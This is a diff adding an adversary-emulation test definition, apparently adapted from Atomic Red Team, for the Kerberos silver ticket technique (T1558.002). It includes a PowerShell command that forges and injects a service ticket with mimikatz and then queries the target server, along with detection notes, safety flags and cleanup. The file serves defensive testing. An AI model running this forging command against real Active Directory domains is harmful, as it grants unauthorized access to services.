@@ -1,0 +1,81 @@
+attack_technique: T1558.002
+display_name: 'Steal or Forge Kerberos Tickets: Silver Ticket'
+tactics:
+  - credential-access
+description: Adversaries forge Kerberos service tickets with a service account's key, getting access to that service
+  without contacting a domain controller.
+defenses:
+  - Regular rotation of computer and service account keys; AES-only service accounts.
+  - PAC validation where supported.
+tests:
+  - id: 536d72c2-406d-468c-a3ef-85cc921bbd53
+    name: Silver ticket for a host's HOST service forged and injected with mimikatz
+    description: Forges a Kerberos service ticket for HOST/<logon server> with mimikatz kerberos::golden /service,
+      injects it into the session and uses it with schtasks /query against that server.
+    source:
+      type: art
+      art_guid: 385e59aa-113e-4711-84d9-f637aef01f2c
+      art_name: Crafting Active Directory silver tickets with mimikatz
+      changes: The ticket is injected into the test's own session after klist purge (ART pipes a password into runas
+        /netonly, which runas ignores, so its batch file never runs in a new session); mimikatz comes from the hash-pinned
+        manifest; the default AES key is ART's made-up key, so the server rejects the ticket unless you give the computer
+        account's real key; success checks mimikatz submitted the ticket; cleanup purges the session's tickets.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      domain_sid:
+        description: Domain SID; DEFAULT looks it up.
+        type: string
+        default: S-1-5-21-DEFAULT
+      account:
+        description: User name put in the ticket.
+        type: string
+        default: silverticketfakeuser
+      target:
+        description: Target server short name; empty uses the logon server.
+        type: string
+        default: ''
+      service_aes256_key:
+        description: AES256 key of the target computer account (ART's default is made up).
+        type: string
+        default: b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+    dependencies:
+      - tool: mimikatz
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $domain = (Get-CimInstance Win32_ComputerSystem).Domain
+        $sid = "#{domain_sid}"
+        if ($sid -match "DEFAULT") { $s = (New-Object Security.Principal.NTAccount "$domain\krbtgt").Translate([Security.Principal.SecurityIdentifier]).Value; $sid = $s.Substring(0, $s.LastIndexOf("-")) }
+        $target = if ("#{target}") { "#{target}" } else { $env:LOGONSERVER -replace "\\", "" }
+        klist purge | Out-Null
+        $out = & "#{tool:mimikatz}" "kerberos::golden /domain:$domain /sid:$sid /aes256:#{service_aes256_key} /user:#{account} /service:HOST /target:$target.$domain /ptt" "exit" 2>&1 | Out-String
+        $out
+        schtasks /query /S "$target.$domain" 2>&1 | Select-Object -First 5
+        klist | Out-String | Write-Output
+        if ($out -notmatch "successfully submitted") { exit 1 }
+        exit 0
+    success_criteria: mimikatz reports the silver ticket submitted for the current session.
+    cleanup:
+      shell: powershell
+      command: klist purge | Out-Null
+      verify: if ((klist | Out-String) -match "#{account}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Service tickets presented to servers with no matching TGS request on a DC (4769 missing for 4624/4634
+        Kerberos logons), tickets with unusual lifetimes or encryption, and mimikatz kerberos::golden on endpoints.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1558/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.002/T1558.002.yaml
